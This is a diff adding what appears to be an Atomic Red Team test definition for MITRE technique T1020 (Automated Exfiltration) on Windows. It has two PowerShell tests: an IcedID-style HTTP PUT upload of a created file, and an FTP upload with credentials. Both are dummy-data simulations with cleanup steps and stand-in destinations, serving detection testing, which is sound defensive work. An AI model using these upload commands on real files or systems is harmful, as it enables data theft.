@@ -1,0 +1,65 @@
+technique_id: T1020
+name: Automated Exfiltration
+platform: windows
+tests:
+- name: IcedID Botnet HTTP PUT
+  description: 'Creates a text file
+
+    Tries to upload to a server via HTTP PUT method with ContentType Header
+
+    Deletes a created file'
+  command: '$fileName = "#{file}"
+
+    $url = "#{domain}"
+
+    $file = New-Item -Force $fileName -Value "This is ART IcedID Botnet Exfil Test"
+
+    $contentType = "application/octet-stream"
+
+    try {Invoke-WebRequest -Uri $url -Method Put -ContentType $contentType -InFile
+    $fileName} catch{}'
+  cleanup: '$fileName = "#{file}"
+
+    Remove-Item -Path $fileName -ErrorAction Ignore'
+  input_arguments:
+    file:
+      description: Exfiltration File
+      type: string
+      default: C:\temp\T1020_exfilFile.txt
+    domain:
+      description: Destination Domain
+      type: url
+      default: https://google.com
+- name: Exfiltration via Encrypted FTP
+  description: Simulates encrypted file transfer to an FTP server. For testing purposes,
+    a free FTP testing portal is available at https://sftpcloud.io/tools/free-ftp-server,
+    providing a temporary FTP server for 60 minutes. Use this service responsibly
+    for testing and validation only.
+  command: '$sampleData = "Sample data for exfiltration test"
+
+    Set-Content -Path "#{sampleFile}" -Value $sampleData
+
+    $ftpUrl = "#{ftpServer}"
+
+    $creds = Get-Credential -Credential "#{credentials}"
+
+    Invoke-WebRequest -Uri $ftpUrl -Method Put -InFile "#{sampleFile}" -Credential
+    $creds
+
+    '
+  cleanup: 'Remove-Item -Path "#{sampleFile}" -ErrorAction Ignore
+
+    '
+  input_arguments:
+    sampleFile:
+      description: Path of the sample file to exfiltrate.
+      type: String
+      default: C:\temp\T1020__FTP_sample.txt
+    ftpServer:
+      description: FTP server URL.
+      type: Url
+      default: ftp://example.com
+    credentials:
+      description: FTP server credentials.
+      type: String
+      default: '[user:password]'
